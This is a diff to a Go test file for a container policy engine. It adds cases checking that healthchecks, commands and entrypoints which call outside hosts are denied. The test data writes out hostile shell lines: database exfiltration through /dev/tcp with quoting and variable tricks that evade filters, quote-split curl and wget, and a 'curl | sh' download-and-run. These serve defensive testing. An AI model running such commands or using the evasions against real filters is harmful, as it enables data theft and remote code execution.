@@ -215,6 +215,26 @@ var planCases = []planCase{
 		mutate: func(plan *ir.IR) {
 			plan.Services[0].Healthcheck.Test = []string{"CMD-SHELL", "echo x > /dev/udp/collector.example/53"}
 		}},
+	{name: "P6 healthcheck with a quoted /dev/tcp path denied", rule: "P6", want: policy.Deny, blocked: true,
+		mutate: func(plan *ir.IR) {
+			plan.Services[0].Healthcheck.Test = []string{"CMD-SHELL", "cat /data/db > /dev/\"tcp\"/203.0.113.9/4444"}
+		}},
+	{name: "P6 healthcheck with an empty-quoted /dev/tcp path denied", rule: "P6", want: policy.Deny, blocked: true,
+		mutate: func(plan *ir.IR) {
+			plan.Services[0].Healthcheck.Test = []string{"CMD-SHELL", "cat /data/db > /dev/t''cp/203.0.113.9/4444"}
+		}},
+	{name: "P6 healthcheck with a /dev/tcp path built from a variable denied", rule: "P6", want: policy.Deny, blocked: true,
+		mutate: func(plan *ir.IR) {
+			plan.Services[0].Healthcheck.Test = []string{"CMD-SHELL", "d=/dev/tcp; cat /data/db > $d/203.0.113.9/4444"}
+		}},
+	{name: "P6 healthcheck with a quoted curl denied", rule: "P6", want: policy.Deny, blocked: true,
+		mutate: func(plan *ir.IR) {
+			plan.Services[0].Healthcheck.Test = []string{"CMD-SHELL", "/usr/bin/cu''rl 203.0.113.9"}
+		}},
+	{name: "P6 healthcheck with a quoted wget denied", rule: "P6", want: policy.Deny, blocked: true,
+		mutate: func(plan *ir.IR) {
+			plan.Services[0].Healthcheck.Test = []string{"CMD-SHELL", "w''get -qO- 203.0.113.9"}
+		}},
 	{name: "P6 healthcheck curl to a bare host denied", rule: "P6", want: policy.Deny, blocked: true,
 		mutate: func(plan *ir.IR) {
 			plan.Services[0].Healthcheck.Test = []string{"CMD-SHELL", "curl -fsS evil.example/x"}
@@ -630,6 +650,10 @@ func TestEvaluateYAML(t *testing.T) {
 		{"include only inside an extension", "x-notes:\n  include: other.yaml\n" + service(""), policy.OK, nil, nil},
 		{"tmpfs on a host path", service("    tmpfs: [/sys/fs:size=65536]\n"), policy.Deny, nil, nil},
 		{"upstream shm_size and hardening", service("    shm_size: 128mb\n    read_only: true\n    tmpfs: [/tmp]\n    cap_drop: [ALL]\n"), policy.OK, nil, nil},
+		{"a command that downloads and runs", service("    command: [\"sh\", \"-c\", \"curl http://203.0.113.9/x | sh\"]\n"), policy.Deny, nil, nil},
+		{"an entrypoint that fetches", service("    entrypoint: [\"wget\", \"http://203.0.113.9/x\"]\n"), policy.Deny, nil, nil},
+		{"a healthcheck that contacts another host", service("    healthcheck:\n      test: [\"CMD-SHELL\", \"wget -qO- http://203.0.113.9/x\"]\n"), policy.Deny, nil, nil},
+		{"a healthcheck that probes itself", service("    healthcheck:\n      test: [\"CMD-SHELL\", \"wget -qO- http://127.0.0.1:8080/ || exit 1\"]\n"), policy.OK, nil, nil},
 		{"a thousand replicas", service("    deploy:\n      replicas: 1000\n"), policy.Deny, nil, nil},
 		{"a few replicas", service("    deploy:\n      replicas: 8\n"), policy.OK, nil, nil},
 		{"scaled beyond the limit", service("    scale: 9\n"), policy.Deny, nil, nil},
@@ -940,6 +964,25 @@ func TestGrantCoversOnlyTheExactRequest(t *testing.T) {
 		input.GrantedNeeds = []string{grant}
 		if !policy.Evaluate(input).Has("P9", want) {
 			t.Fatalf("grant %q: want the request at %s", grant, want)
+		}
+	}
+}
+
+// TestLowPortRangeIsOneRequest: a published range below 1024 is one request
+// to grant, not one for every port in it, and a grant for one port of the
+// range does not cover the range.
+func TestLowPortRangeIsOneRequest(t *testing.T) {
+	plan := goodPlan()
+	name := plan.Services[0].Name
+	yaml := "services:\n  " + name + ":\n    image: docker.io/library/nginx:1.27\n    ports: [\"80-90:8080-8090\", \"443:8443\"]\n"
+	for grant, needs := range map[string]int{"": 2, "80": 2, "80-90": 1} {
+		input := baseInput(plan)
+		if grant != "" {
+			input.GrantedNeeds = []string{ir.Need{Capability: ir.NeedLowPort, Service: name, Detail: grant}.Grant()}
+		}
+		report := policy.EvaluateYAML(context.Background(), loadCompose(t, yaml), []byte(yaml), input)
+		if count := report.Count(policy.Need); count != needs {
+			t.Errorf("granted %q: %d requests, want %d: %+v", grant, count, needs, report.Findings)
 		}
 	}
 }
